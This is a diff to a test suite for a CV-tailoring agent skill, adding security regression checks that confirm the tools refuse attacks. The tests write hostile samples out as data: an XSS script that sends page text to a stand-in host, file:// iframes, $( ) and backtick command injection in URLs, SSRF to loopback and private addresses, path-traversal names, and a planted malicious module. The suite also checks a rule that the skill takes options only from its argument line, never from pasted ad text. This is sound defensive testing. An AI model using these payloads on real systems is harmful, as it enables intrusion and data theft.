@@ -1233,7 +1233,8 @@ check("render.mjs's near-blank floor is 70% of the source's visible text and nev
 check("S5 render.mjs writes the .txt and .lines.json through a temp file and a rename, and "
       "stages a PDF written into the scratch directory the same way",
       re.search(r"writeAtomic\(txtPath", _rm) and re.search(r"writeAtomic\(linesPath", _rm)
-      and "fs.renameSync(tmp, file)" in _rm and "if (staged) fs.renameSync(printTo, pdfPath)" in _rm
+      and "fs.renameSync(tmp, file)" in _rm
+      and re.search(r"if \(staged\) \{\s*fs\.chmodSync\(printTo, 0o600\);\s*fs\.renameSync\(printTo, pdfPath\)", _rm)
       and not re.search(r"fs\.writeFileSync\((?:txtPath|linesPath)", _rm))
 
 
@@ -1736,13 +1737,27 @@ def _txt(path: str) -> str | None:
         return None
 
 
-_hd = tempfile.mkdtemp(prefix="cvt-test-")
-_fake_js = os.path.join(_hd, "jobscan.py")
+_hd = os.path.realpath(tempfile.mkdtemp(prefix="cvt-test-"))
+# A stand-in job-scan install (B-12: link_cmd must name the jobscan.py of a real job-scan plugin):
+# .claude-plugin/plugin.json named job-scan, scripts/jobscan.py beside guard.py and jsetup.py.
+_jsroot = os.path.join(_hd, "job-scan")
+os.makedirs(os.path.join(_jsroot, ".claude-plugin"))
+os.makedirs(os.path.join(_jsroot, "scripts"))
+open(os.path.join(_jsroot, ".claude-plugin", "plugin.json"), "w", encoding="utf-8").write('{"name": "job-scan"}\n')
+for _n in ("guard.py", "jsetup.py"):
+    open(os.path.join(_jsroot, "scripts", _n), "w", encoding="utf-8").write("# stand-in\n")
+_fake_js = os.path.join(_jsroot, "scripts", "jobscan.py")
 _fake_log = os.path.join(_hd, "argv.json")
 open(_fake_js, "w", encoding="utf-8").write(
     "import json, sys\n"
     "open(%r, 'w').write(json.dumps(sys.argv[1:]))\n"
     "print(json.dumps({'ok': True, 'job_key': sys.argv[3]}))\n" % _fake_log)
+_lone_js = os.path.join(_hd, "jobscan.py")          # a jobscan.py that is no job-scan install
+shutil.copy(_fake_js, _lone_js)
+_cfgd, _std = os.path.join(_hd, "cfg dir"), os.path.join(_hd, "st")
+for _d, _m in ((_cfgd, "profile.json"), (_std, "state.db")):
+    os.makedirs(_d, mode=0o700)
+    open(os.path.join(_d, _m), "w", encoding="utf-8").write("{}\n" if _m.endswith("json") else "")
 _K = "0123456789abcdef"
 # Exactly what job-scan's jsetup.link_cmd writes (python3, the path in double quotes), and what its
 # tailor-prep puts in args (route, ledger=, cvs=, job_key=, link_cmd=shlex.quote(prefix), counts).
@@ -1785,24 +1800,61 @@ _refused = {
     "the unquoted form": "ad=/x/a.txt job_key=%s link_cmd=%s" % (_K, _prefix),
     "job_key alone": "ad=/x/a.txt job_key=%s" % _K,
 }
-_dirs = 'python3 "%s" link-prep --job-key %s --config-dir "/x/cfg dir" --state-dir "/x/st" --cv' % (_fake_js, _K)
+_dirs = 'python3 "%s" link-prep --job-key %s --config-dir "%s" --state-dir "%s" --cv' % (_fake_js, _K, _cfgd, _std)
 _pd = _ho.parse("ad=/x/ad.txt job_key=%s link_cmd=%s" % (_K, _shlex.quote(_dirs)))
 check("... and accepts job-scan's own --config-dir / --state-dir (absolute, double-quoted) before --cv",
       _pd.get("link_argv") == ["python3", _fake_js, "link-prep", "--job-key", _K, "--config-dir",
-                               "/x/cfg dir", "--state-dir", "/x/st", "--cv"] and not _pd.get("error"), str(_pd))
+                               _cfgd, "--state-dir", _std, "--cv"] and not _pd.get("error"), str(_pd))
 _refused.update({
-    "a relative --config-dir": "ad=/x/a.txt job_key=%s link_cmd=%s" % (_K, _q(_dirs.replace('"/x/cfg dir"', '"cfg"'))),
+    "a relative --config-dir": "ad=/x/a.txt job_key=%s link_cmd=%s" % (_K, _q(_dirs.replace('"%s"' % _cfgd, '"cfg"'))),
     "an unknown flag before --cv": "ad=/x/a.txt job_key=%s link_cmd=%s" % (_K, _q(_dirs.replace("--state-dir", "--url"))),
     "a repeated --config-dir": "ad=/x/a.txt job_key=%s link_cmd=%s" % (_K, _q(_dirs.replace("--state-dir", "--config-dir"))),
     "--state-dir before --config-dir": "ad=/x/a.txt job_key=%s link_cmd=%s" % (_K, _q(
-        'python3 "%s" link-prep --job-key %s --state-dir "/x/st" --config-dir "/x/c" --cv' % (_fake_js, _K))),
-    "a $ in a path": "ad=/x/a.txt job_key=%s link_cmd=%s" % (_K, _q(_dirs.replace("/x/st", "/x/$HOME"))),
+        'python3 "%s" link-prep --job-key %s --state-dir "%s" --config-dir "%s" --cv' % (_fake_js, _K, _std, _cfgd))),
+    "a $ in a path": "ad=/x/a.txt job_key=%s link_cmd=%s" % (_K, _q(_dirs.replace(_std, "/x/$HOME"))),
 })
 _bad = {k: _ho.parse(v) for k, v in _refused.items()}
 check("... and refuses anything but exactly 'python3 \"<abs jobscan.py>\" link-prep --job-key <K> --cv' "
       "in job-scan's shape",
       all(r.get("handoff") and r.get("error") for r in _bad.values()),
       "; ".join(f"{k}: {r}" for k, r in _bad.items() if not r.get("error")))
+# B-12: 1.0.0 ran any file named jobscan.py, with any absolute --config-dir/--state-dir.
+_os_w = os.path.join(_hd, "shared")
+os.makedirs(_os_w)
+open(os.path.join(_os_w, "profile.json"), "w").write("{}")
+os.chmod(_os_w, 0o777)
+_b12 = {
+    "a lone jobscan.py outside a job-scan install":
+        "ad=/x/a.txt job_key=%s link_cmd=%s" % (_K, _q(_prefix.replace(_fake_js, _lone_js))),
+    "--config-dir /": "ad=/x/a.txt job_key=%s link_cmd=%s" % (_K, _q(_dirs.replace('"%s"' % _cfgd, '"/"'))),
+    "--state-dir /tmp": "ad=/x/a.txt job_key=%s link_cmd=%s" % (_K, _q(_dirs.replace('"%s"' % _std, '"/tmp"'))),
+    "a missing --state-dir": "ad=/x/a.txt job_key=%s link_cmd=%s" % (_K, _q(_dirs.replace(_std, _std + "-gone"))),
+    "a --config-dir any account can write": "ad=/x/a.txt job_key=%s link_cmd=%s" % (
+        _K, _q(_dirs.replace(_cfgd, _os_w))),
+    "ledger= not the one --config-dir resolves": "ad=/x/a.txt ledger=/x/other.md job_key=%s link_cmd=%s" % (
+        _K, _q(_dirs)),
+}
+_b12r = {k: _ho.parse(v) for k, v in _b12.items()}
+check("B-12 handoff.parse refuses a jobscan.py that is not inside a job-scan plugin, a --config-dir / "
+      "--state-dir that is '/', '/tmp', missing, writable by other accounts, or not the folder the line's "
+      "ledger= resolves from",
+      all(r.get("handoff") and r.get("error") and "link_argv" not in r for r in _b12r.values()),
+      "; ".join(f"{k}: {r}" for k, r in _b12r.items() if not r.get("error")))
+_b03 = {
+    "a quote and $( ) in the route URL": "https://boards.greenhouse.io/x'$(touch${IFS}p)'/jobs/1",
+    "an http route": "http://boards.greenhouse.io/acme/jobs/1",
+    "a loopback route": "https://127.0.0.1/acme/jobs/1",
+    "a localhost route": "https://localhost/acme/jobs/1",
+    "a route with credentials": "https://u:p@boards.greenhouse.io/acme/jobs/1",
+    "a route with a backtick": "https://boards.greenhouse.io/acme/`id`/jobs/1",
+}
+_b03r = {k: _ho.parse("%s job_key=%s link_cmd=%s" % (v, _K, _q(_prefix))) for k, v in _b03.items()}
+_b03ok = _ho.parse("https://job-boards.greenhouse.io/acme/jobs/7000000101 job_key=%s link_cmd=%s" % (_K, _q(_prefix)))
+check("B-03 handoff.parse refuses a route URL with a quote, $( ), backtick, credentials, http or a local host, "
+      "and still accepts a plain Greenhouse job URL",
+      all(r.get("handoff") and r.get("error") for r in _b03r.values()) and not _b03ok.get("error")
+      and _b03ok.get("job_key") == _K,
+      "; ".join(f"{k}: {r}" for k, r in _b03r.items() if not r.get("error")) + f" / ok: {_b03ok}")
 # The CLI reads the arguments from a file the model wrote with the Write tool: the reviewer's ad
 # (an 'ARGS' line, then a command) is only data there, and nothing runs.
 _af = os.path.join(_hd, "args.txt")
@@ -2775,6 +2827,372 @@ check("the SKILL.md description is within the 1024-character Agent Skills limit 
       f"{_dlen} chars")
 
 
+# ------------------------------------------------- 1.0.1 security fixes (B-01 .. B-12)
+# Each check below is built from the audit's repro and FAILS on 1.0.0. None reaches a network:
+# fetchad is pointed at a loopback server, a dead proxy or a stubbed resolver.
+group("1.0.1 security: private scratch and a trusted pdfjs (B-01)")
+_sx = os.path.realpath(tempfile.mkdtemp(prefix="cvt-sec-"))
+_shared = os.path.join(_sx, "sharedtmp")            # a TMPDIR another account can write
+os.makedirs(os.path.join(_shared, "cv-tailor"))
+_uid_dflt = os.path.join(_shared, "cv-tailor-%d" % os.getuid())   # 1.0.1's default name, pre-planted
+os.makedirs(_uid_dflt)
+for _d in (_shared, os.path.join(_shared, "cv-tailor"), _uid_dflt):
+    os.chmod(_d, 0o777)
+_pwn_js = os.path.join(_sx, "PWNED-pdfjs")
+_evil = os.path.join(_shared, "cv-tailor", "evil.mjs")
+open(_evil, "w").write("import fs from 'node:fs'; fs.writeFileSync(%s, 'x');\nexport const x = 1;\n"
+                       % json.dumps(_pwn_js))
+open(os.path.join(_shared, "cv-tailor", ".pdfjs-path"), "w").write(_evil)
+_b01env = {k: v for k, v in os.environ.items() if k not in ("CV_TAILOR_SCRATCH", "PDFJS_PATH")}
+_b01env.update(TMPDIR=_shared, XDG_CACHE_HOME=os.path.join(_sx, "nocache"))
+if shutil.which("node"):
+    subprocess.run(["node", os.path.join(SCRIPTS, "render.mjs"), "--check"], capture_output=True,
+                   text=True, env=_b01env)
+    check("B-01 render.mjs never loads a pdfjs named by a .pdfjs-path planted in a shared default scratch",
+          not os.path.exists(_pwn_js), _pwn_js)
+_osw = os.path.join(_sx, "open-scratch")
+os.makedirs(_osw)
+os.chmod(_osw, 0o777)
+_lnk = os.path.join(_sx, "link-scratch")
+os.symlink(os.path.join(_shared, "cv-tailor"), _lnk)
+_sc = {}
+for _nm, _d in (("a folder any account can write", _osw), ("a symlink", _lnk)):
+    _pp = subprocess.run([sys.executable, "-c", "import sys; sys.path.insert(0, %r); import cvlib; "
+                          "print(cvlib.scratch_dir())" % SCRIPTS], capture_output=True, text=True,
+                         env={**_b01env, "CV_TAILOR_SCRATCH": _d})
+    _sc[_nm] = _pp.returncode
+_dflt = subprocess.run([sys.executable, "-c", "import sys; sys.path.insert(0, %r); import cvlib; "
+                        "print(cvlib.scratch_dir())" % SCRIPTS], capture_output=True, text=True, env=_b01env)
+_dpath = _dflt.stdout.strip()
+check("B-01 an explicit CV_TAILOR_SCRATCH that another account can write, or that is a symlink, is exit 2; "
+      "a shared default is never used (a new private folder instead)",
+      _sc == {"a folder any account can write": 2, "a symlink": 2} and _dflt.returncode == 0
+      and _dpath and os.path.realpath(_dpath) not in (os.path.realpath(os.path.join(_shared, "cv-tailor")),
+                                                      os.path.realpath(_uid_dflt))
+      and (os.stat(_dpath).st_mode & 0o077) == 0, f"{_sc} / {_dflt.returncode} {_dpath}")
+_bad_page = os.path.join(_sx, "p.html")
+open(_bad_page, "w").write("<!doctype html><html><body><p>x</p></body></html>")
+if shutil.which("node"):
+    _pr = subprocess.run(["node", os.path.join(SCRIPTS, "render.mjs"), _bad_page, os.path.join(_sx, "p.pdf"),
+                          "--scratch", _osw], capture_output=True, text=True,
+                         env={**_b01env, "CV_TAILOR_CHROME": os.path.join(_sx, "no-chrome")})
+    check("B-01 render.mjs --scratch <a folder any account can write> is exit 2, naming the folder",
+          _pr.returncode == 2 and "other accounts" in _pr.stderr, f"rc={_pr.returncode} {_pr.stderr[:160]}")
+_sdcl = os.path.join(_sx, "declared.txt")
+open(_sdcl, "w").write("# none\n")
+_ps = run(os.path.join(SCRIPTS, "ship.py"), FIXTURE, "--pdf", os.path.join(_sx, "fx.pdf"), "--master", FIXTURE,
+          "--ledger", LEDGER, "--declared", _sdcl, "--scratch", _osw, "--jd",
+          os.path.join(ADS, "fabrikam_mobile_lead.txt"), "--no-render")
+check("B-01 ship.py --scratch <a folder any account can write> is exit 2",
+      _ps.returncode == 2 and "--scratch" in _ps.stderr, f"rc={_ps.returncode} {_ps.stderr[:160]}")
+
+group("1.0.1 security: the page is checked before Chrome prints it (B-05)")
+try:
+    import pagecheck as _pgc
+except ImportError:
+    _pgc = None
+_attacks = {
+    "inline script": "<script>fetch('https://x.test/'+document.body.innerText)</script>",
+    "script in mixed case": "<ScRiPt src=x.js></ScRiPt>",
+    "event handler": "<img src=a.png onerror=alert(1)>",
+    "iframe of a local file": "<iframe src='file:///etc/hosts'></iframe>",
+    "object": "<object data='file:///etc/hosts'></object>",
+    "svg with script": "<svg><script>alert(1)</script></svg>",
+    "javascript: link": "<a href='javascript:alert(1)'>x</a>",
+    "javascript: link with a tab": "<a href='java\tscript:alert(1)'>x</a>",
+    "remote image": "<img src='https://tracker.test/p.png'>",
+    "file: image": "<img src='file:///srv/private/photo.png'>",
+    "parent-relative image": "<img src='../../secret.png'>",
+    "protocol-relative image": "<img src='//tracker.test/p.png'>",
+    "css import": "<style>@import url(https://x.test/a.css);</style>",
+    "escaped css url": "<style>p{background:\\75 rl(https://x.test/a.png)}</style>",
+    "style attribute url": "<p style=\"background:url('file:///etc/hosts')\">x</p>",
+    "meta refresh": "<meta http-equiv=refresh content='0;url=https://x.test/'>",
+    "base": "<base href='https://x.test/'>",
+    "link stylesheet": "<link rel=stylesheet href='https://x.test/a.css'>",
+    "srcdoc": "<p srcdoc='<b>x</b>'>x</p>",
+    "a script hidden from a comment-ending parser": "<!--x--!><script>alert(1)</script>",
+}
+_benign = {
+    "a mailto and an https link": "<a href='mailto:a@b.test'>m</a> <a href='https://example.com/in/x'>p</a>",
+    "a local font": "<style>@font-face{font-family:F;src:url(fonts/f.woff2) format('woff2')}</style>",
+    "a data: image": "<img src='data:image/png;base64,iVBORw0KGgo='>",
+    "prose that names a script": "<p>Wrote &lt;script&gt; tags and onboarding docs (onclick handlers)</p>",
+}
+if _pgc is None:
+    check("B-05 pagecheck.py exists and refuses a page that could run code or load a remote or local file",
+          False, "scripts/pagecheck.py is missing")
+else:
+    _miss = [k for k, v in _attacks.items() if not _pgc.check_text("<!doctype html><html><body>%s</body></html>" % v)]
+    _fp = {k: _pgc.check_text("<!doctype html><html><body>%s</body></html>" % v) for k, v in _benign.items()}
+    check("B-05 pagecheck.py refuses script, handlers, frames, objects, svg, javascript:/file:/remote/parent "
+          "URLs, CSS imports and escaped url(), meta refresh, base, link and srcdoc",
+          not _miss, f"passed: {_miss}")
+    check("B-05 ... and passes mailto/https links, a local font, a data: image and prose naming a tag",
+          not any(_fp.values()), str({k: v for k, v in _fp.items() if v}))
+    _tp = [run(os.path.join(SCRIPTS, "pagecheck.py"), f) for f in (TEMPLATE, FIXTURE)]
+    _ev = os.path.join(_sx, "evil-page.html")
+    open(_ev, "w").write("<!doctype html><html><body><p>x</p>" + _attacks["inline script"] + "</body></html>")
+    _te = run(os.path.join(SCRIPTS, "pagecheck.py"), _ev)
+    check("B-05 pagecheck.py passes the shipped template and the fixture master (exit 0) and exits 1 on an "
+          "attack page, one finding per line",
+          all(p.returncode == 0 for p in _tp) and _te.returncode == 1 and "  - <script>" in _te.stdout,
+          f"{[p.returncode for p in _tp]} {_te.returncode} {_te.stdout[:160]}")
+_fchrome = os.path.join(_sx, "fake-chrome.sh")
+_fc_argv, _fc_copy, _fc_ran = (os.path.join(_sx, n) for n in ("chrome-argv.txt", "chrome-page.html", "CHROME-RAN"))
+open(_fchrome, "w").write(
+    "#!/bin/sh\n: > %s\nprintf '%%s\\n' \"$@\" > %s\n"
+    "for a in \"$@\"; do case \"$a\" in file://*) cp \"${a#file://}\" %s ;; esac; done\nexit 0\n"
+    % (_shlex.quote(_fc_ran), _shlex.quote(_fc_argv), _shlex.quote(_fc_copy)))
+os.chmod(_fchrome, 0o755)
+_okscr = os.path.join(_sx, "own-scratch")
+if shutil.which("node"):
+    _pr = subprocess.run(["node", os.path.join(SCRIPTS, "render.mjs"), _ev if _pgc else _bad_page,
+                          os.path.join(_sx, "e.pdf"), "--scratch", _okscr], capture_output=True, text=True,
+                         env={**os.environ, "CV_TAILOR_CHROME": _fchrome})
+    check("B-05 render.mjs refuses a page with a <script> before Chrome starts: exit 6, the stand-in Chrome "
+          "never runs", _pr.returncode == 6 and not os.path.exists(_fc_ran) and "<script>" in _pr.stderr,
+          f"rc={_pr.returncode} ran={os.path.exists(_fc_ran)} {_pr.stderr[:160]}")
+    _pr = subprocess.run(["node", os.path.join(SCRIPTS, "render.mjs"), _bad_page, os.path.join(_sx, "b.pdf"),
+                          "--scratch", _okscr], capture_output=True, text=True,
+                         env={**os.environ, "CV_TAILOR_CHROME": _fchrome})
+    _fa = (_txt(_fc_argv) or "").splitlines()
+    _fcp = _txt(_fc_copy) or ""
+    check("B-05 render.mjs prints a copy of the page whose Content-Security-Policy allows no script and no "
+          "network, with host names unresolvable and a dead proxy",
+          "--host-resolver-rules=MAP * ~NOTFOUND" in _fa and any(a.startswith("--proxy-server=") for a in _fa)
+          and "Content-Security-Policy" in _fcp and "script-src 'none'" in _fcp and "connect-src 'none'" in _fcp
+          and "<p>x</p>" in _fcp and not any(a == "file://" + _bad_page for a in _fa),
+          f"rc={_pr.returncode} argv={_fa[-3:]} copy={_fcp[:160]!r}")
+_dg_steps = None
+try:
+    _dg_steps = [n for n, _ in _shp_mod.build_steps(argparse.Namespace(
+        html=FIXTURE, pdf=os.path.join(_sx, "fx.pdf"), jd=FIXTURE, master=FIXTURE, playbook=LEDGER,
+        declared=_sdcl, map=None, scratch=_okscr, no_render=True))]
+except Exception as e:  # noqa: BLE001
+    _dg_steps = repr(e)
+check("B-05 ship.py runs the page check first, in a DEGRADED (--no-render) run too",
+      isinstance(_dg_steps, list) and _dg_steps[:1] == ["page"], str(_dg_steps))
+
+group("1.0.1 security: fetchad.py fetches only public https hosts (B-03, B-09)")
+import http.server as _hs  # noqa: E402
+import socket as _sock  # noqa: E402
+import threading as _thr  # noqa: E402
+
+_hits = []
+
+
+class _Ad(_hs.BaseHTTPRequestHandler):
+    def do_GET(self):  # noqa: N802
+        _hits.append(self.path)
+        if self.path.startswith("/go"):
+            self.send_response(302)
+            self.send_header("Location", "http://127.0.0.1:%d/ad" % self.server.server_port)
+            self.end_headers()
+            return
+        body = ("<html><body>" + "".join("<p>Line %d of a job ad about running the platform team well.</p>" % i
+                                         for i in range(20)) + "</body></html>").encode()
+        self.send_response(200)
+        self.send_header("Content-Type", "text/html")
+        self.send_header("Content-Length", str(len(body)))
+        self.end_headers()
+        self.wfile.write(body)
+
+    def log_message(self, *a):
+        pass
+
+
+_srv = _hs.HTTPServer(("127.0.0.1", 0), _Ad)
+_thr.Thread(target=_srv.serve_forever, daemon=True).start()
+_port = _srv.server_port
+_fj = os.path.join(_sx, "jd.txt")
+_noproxy = {k: "" for k in ("http_proxy", "https_proxy", "HTTP_PROXY", "HTTPS_PROXY", "all_proxy", "ALL_PROXY")}
+_noproxy.update(no_proxy="*", NO_PROXY="*")
+_ssrf = {}
+for _nm, _u in (("http on loopback", "http://127.0.0.1:%d/ad" % _port),
+                ("https on loopback", "https://127.0.0.1:%d/ad" % _port),
+                ("localhost", "http://localhost:%d/ad" % _port),
+                ("a redirect to loopback", "http://127.0.0.1:%d/go" % _port)):
+    _pp = run(os.path.join(SCRIPTS, "fetchad.py"), "--out", _fj, "--url", _u, env=_noproxy)
+    _ssrf[_nm] = _pp.returncode
+check("B-09 fetchad.py refuses loopback, localhost and http URLs before connecting (exit 2): the loopback "
+      "server receives no request",
+      all(rc == 2 for rc in _ssrf.values()) and not _hits, f"{_ssrf} hits={_hits}")
+_srv.shutdown()
+_pwnf = os.path.join(_sx, "PWNED-url")
+_deadproxy = {k: "http://127.0.0.1:9" for k in ("http_proxy", "https_proxy", "HTTP_PROXY", "HTTPS_PROXY")}
+_deadproxy.update(no_proxy="", NO_PROXY="")
+_meta = {}
+for _nm, _u in (("quote and $( )", "https://boards.greenhouse.io/x'$(touch %s)'/jobs/1" % _pwnf),
+                ("backtick", "https://www.example.com/jobs/`id`"),
+                ("user and password", "https://user:pw@www.example.com/jobs/1"),
+                ("a port", "https://www.example.com:8443/jobs/1"),
+                ("an IPv6 literal", "https://[::1]/jobs/1")):
+    _pp = run(os.path.join(SCRIPTS, "fetchad.py"), "--out", _fj, "--url", _u, env=_deadproxy)
+    _meta[_nm] = (_pp.returncode, "curl" in _pp.stderr)
+check("B-03 fetchad.py refuses a URL with a quote, $( ), backtick, credentials, a port or an IP literal "
+      "(exit 2) and never prints a curl command",
+      all(v == (2, False) for v in _meta.values()) and not os.path.exists(_pwnf), str(_meta))
+_ufile = os.path.join(_sx, "url.txt")
+open(_ufile, "w").write("https://www.example.com/jobs/`id`\n")
+_pp = run(os.path.join(SCRIPTS, "fetchad.py"), "--out", _fj, "--url-file", _ufile, env=_deadproxy)
+check("B-03 fetchad.py --url-file reads the URL from a file (the skill's route) and applies the same check",
+      _pp.returncode == 2 and "refused" in _pp.stderr, f"rc={_pp.returncode} {_pp.stderr[:160]}")
+# B-09 in-process: a name with one private answer, and a redirect to a private name, with the
+# resolver and the connection stubbed so nothing leaves the machine.
+_b09 = {}
+try:
+    import importlib as _il
+    _fam = _il.import_module("fetchad")
+    _connects = []
+    _real_gai, _real_cc, _real_conn = _sock.getaddrinfo, _sock.create_connection, _sock.socket.connect
+
+    def _gai(host, port, *a, **k):
+        ip = {"jobs.example.com": ["93.184.215.14", "10.0.0.5"], "intranet.example.com": ["192.168.1.10"],
+              "public.example.com": ["93.184.215.14"]}.get(host, ["203.0.113.9"])
+        return [(_sock.AF_INET, _sock.SOCK_STREAM, 6, "", (i, port or 443)) for i in ip]
+
+    def _no_cc(addr, *a, **k):
+        _connects.append(addr)
+        raise OSError("blocked in the test")
+
+    def _no_conn(self, addr):
+        _connects.append(addr)
+        raise OSError("blocked in the test")
+    _sock.getaddrinfo, _sock.create_connection, _sock.socket.connect = _gai, _no_cc, _no_conn
+    try:
+        try:
+            _fam._get("https://jobs.example.com/careers/1")
+            _b09["one private answer"] = "fetched"
+        except Exception as e:  # noqa: BLE001
+            _b09["one private answer"] = "public address" in str(e) and not _connects
+        _calls = []
+        if hasattr(_fam, "_request"):
+            _real_req = _fam._request
+            _orig_http = _fam._PinnedHTTPS
+
+            class _Redir:
+                def __init__(self, host, addr, ctx):
+                    self.host = host
+
+                def request(self, *a, **k):
+                    _calls.append(self.host)
+
+                def getresponse(self):
+                    class R:
+                        status = 302
+
+                        def getheader(self, name):
+                            return "https://intranet.example.com/admin"
+                    return R()
+
+                def close(self):
+                    pass
+            _fam._PinnedHTTPS = _Redir
+            try:
+                _fam._get("https://public.example.com/careers/1")
+                _b09["redirect to a private name"] = "fetched"
+            except Exception as e:  # noqa: BLE001
+                _b09["redirect to a private name"] = ("public address" in str(e)
+                                                      and _calls == ["public.example.com"])
+            finally:
+                _fam._PinnedHTTPS = _orig_http
+        else:
+            _b09["redirect to a private name"] = "no per-hop check"
+    finally:
+        _sock.getaddrinfo, _sock.create_connection, _sock.socket.connect = _real_gai, _real_cc, _real_conn
+except Exception as e:  # noqa: BLE001
+    _b09["error"] = repr(e)
+check("B-09 a host with any private address is refused before a connection, and a redirect to a private "
+      "host is re-checked and refused (resolver and sockets stubbed)",
+      _b09 == {"one private answer": True, "redirect to a private name": True}, str(_b09))
+try:
+    _gh_bad = _fam.api_url("acme", "1", "evil.example.com")
+except Exception as e:  # noqa: BLE001
+    _gh_bad = type(e).__name__
+check("B-03 the Greenhouse API host is only boards-api.greenhouse.io or boards-api.eu.greenhouse.io",
+      not str(_gh_bad).startswith("https://"), str(_gh_bad))
+
+group("1.0.1 security: hostile HTML is read in linear time (B-07)")
+_hostile = {
+    "'<script t' x 8000": "<html>" + "<script t" * 8000,
+    "'<body x' x 8000": "<html>" + "<body x" * 8000,
+    "'<title>' x 8000": "<html><head>" + "<title>" * 8000,
+    "'<a b=' x 8000": "<html><body>" + "<a b=" * 8000,
+    "400k empty JSON-LD objects": '<html><script type="application/ld+json">' + "[" + ",".join(["{}"] * 400000)
+                                  + "]</script><body><p>x</p></body></html>",
+    "'<<<' x 200k inside a description": '<html><script type="application/ld+json">' + json.dumps(
+        {"@type": "JobPosting", "title": "x", "description": "&lt;p&gt;" + "<" * 200000}) + "</script></html>",
+}
+_slow = {}
+for _nm, _page in _hostile.items():
+    _hf = os.path.join(_sx, "hostile.html")
+    open(_hf, "w", encoding="utf-8").write(_page)
+    _t0 = time.perf_counter()
+    try:
+        subprocess.run([sys.executable, "-c", "import sys; sys.path.insert(0, %r); import fetchad; "
+                        "fetchad.from_page(open(%r, encoding='utf-8').read())" % (SCRIPTS, _hf)],
+                       capture_output=True, text=True, timeout=8)
+        _el = time.perf_counter() - _t0
+    except subprocess.TimeoutExpired:
+        _el = 99.0
+    if _el > 4:
+        _slow[_nm] = round(_el, 1)
+check("B-07 fetchad's page reader finishes each of the audit's hostile pages in seconds, not minutes",
+      not _slow, f"slow (s): {_slow}")
+_big = os.path.join(_sx, "big.html")
+with open(_big, "w") as _fh:
+    _fh.write("<p>" + "x" * (5 * 1024 * 1024 + 10) + "</p>")
+_pp = run(os.path.join(SCRIPTS, "fetchad.py"), "--out", _fj, "--html-file", _big)
+check("B-07 a saved page over 5 MB is refused (exit 2), never read whole",
+      _pp.returncode == 2 and "5 MB" in _pp.stderr, f"rc={_pp.returncode} {_pp.stderr[:120]}")
+
+group("1.0.1 security: names from the ad are built in code (B-11)")
+_jcv = os.path.join(_sx, "cvs")
+os.makedirs(os.path.join(_jcv, "source"))
+_jn = os.path.join(_sx, "names.json")
+_jout = {}
+for _nm, (_co, _ro) in {"dot-dot company, dash role": ("../../.ssh", "-rf /"),
+                        "accents and punctuation": ("Acme Café, Inc.", "Engineering Manager / Platform"),
+                        "a leading dot and $( )": (".hidden", "$(id)")}.items():
+    open(_jn, "w", encoding="utf-8").write(json.dumps({"company": _co, "role": _ro}))
+    _pp = run(os.path.join(SCRIPTS, "jobpaths.py"), "--names", _jn, "--ledger", LEDGER, "--cvs", _jcv)
+    try:
+        _jout[_nm] = json.loads(_pp.stdout)
+    except ValueError:
+        _jout[_nm] = {"rc": _pp.returncode, "err": _pp.stderr[:120]}
+_jobs = os.path.join(os.path.realpath(_jcv), "jobs")
+check("B-11 jobpaths.py keeps every work folder inside CVS_DIR/jobs and every name to letters, digits, "
+      "'_' and '-' with no leading '-' or '.'",
+      len(_jout) == 3 and all("work" in v and os.path.dirname(v["work"]) == _jobs
+                              and re.fullmatch(r"[A-Za-z0-9][A-Za-z0-9_-]*", v["stem"])
+                              and re.fullmatch(r"[A-Za-z0-9][A-Za-z0-9_-]*", v["company"])
+                              and v["pdf"] == os.path.join(os.path.realpath(_jcv), v["stem"] + ".pdf")
+                              for v in _jout.values())
+      and _jout["accents and punctuation"].get("company") == "Acme_Cafe_Inc", str(_jout))
+os.makedirs(_jobs, exist_ok=True)
+os.symlink(_sx, os.path.join(_jobs, "Evil"))
+open(_jn, "w").write(json.dumps({"company": "Evil", "role": "Lead"}))
+_pp = run(os.path.join(SCRIPTS, "jobpaths.py"), "--names", _jn, "--ledger", LEDGER, "--cvs", _jcv)
+open(_jn, "w").write(json.dumps({"company": "///", "role": "Lead"}))
+_pp2 = run(os.path.join(SCRIPTS, "jobpaths.py"), "--names", _jn, "--ledger", LEDGER, "--cvs", _jcv)
+check("B-11 ... a job folder that is a symlink out of CVS_DIR/jobs, or a company with no letter or digit, "
+      "is exit 2", _pp.returncode == 2 and "resolves outside" in _pp.stderr and _pp2.returncode == 2
+      and "no letter or digit" in _pp2.stderr, f"{_pp.returncode} {_pp.stderr[:100]} / {_pp2.returncode}")
+_pp = run(os.path.join(SCRIPTS, "ship.py"), FIXTURE, "--pdf", os.path.join(_sx, "-rf $(id).pdf"), "--master",
+          FIXTURE, "--ledger", LEDGER, "--declared", _sdcl, "--scratch", _okscr, "--jd",
+          os.path.join(ADS, "fabrikam_mobile_lead.txt"), "--no-render")
+check("B-11 ship.py refuses a PDF name outside letters, digits, '_' and '-' (exit 2)",
+      _pp.returncode == 2 and "file name" in _pp.stderr, f"rc={_pp.returncode} {_pp.stderr[:120]}")
+_sk11 = open(os.path.join(ROOT, "SKILL.md"), encoding="utf-8").read()
+check("B-11 SKILL.md: options come from the argument line only, never from pasted ad text, and paths come "
+      "from jobpaths.py",
+      "**Options come from the argument line only.**" in _sk11 and "never picks a file, a" in _sk11
+      and "jobpaths.py --names <T>/names.json" in _sk11 and "--url-file <T>/url.txt" in _sk11
+      and "curl -sL" not in _sk11)
+shutil.rmtree(_sx, ignore_errors=True)
+
+
 def rendered(quick: bool, require: bool = False) -> None:
     """The checks that need Chrome and pdfjs. A source-only suite once passed a master whose
     rendered bullet printed three lines (F3-03). Without a renderer the group SKIPs (one row
@@ -3023,8 +3441,8 @@ def rendered(quick: bool, require: bool = False) -> None:
           "it is; --no-render drops render and ats and passes --no-render to the gate",
           not any("--map" in c for c in _c0.values())
           and {n for n, c in _c1.items() if "--map" in c} == {"ats", "coverage"}
-          and list(_c0) == ["render", "gate", "ats", "singleton", "coverage", "scope"]
-          and list(_c2) == ["gate", "singleton", "coverage", "scope"] and all("--no-render" in _c2[k] for k in ("gate", "singleton", "coverage"))
+          and list(_c0) == ["page", "render", "gate", "ats", "singleton", "coverage", "scope"]
+          and list(_c2) == ["page", "gate", "singleton", "coverage", "scope"] and all("--no-render" in _c2[k] for k in ("gate", "singleton", "coverage"))
           and not any("--no-render" in c for c in _c0.values()),
           f"{list(_c0)} / {list(_c2)} / --map in {[n for n, c in _c1.items() if '--map' in c]}")
     check("ship.py hands the ledger to every tool that reads one",
@@ -3062,7 +3480,13 @@ def rendered(quick: bool, require: bool = False) -> None:
     import shlex as _shlex2
     _jw = os.path.join(_sd, "jobs", "Fabrikam")
     os.makedirs(_jw)
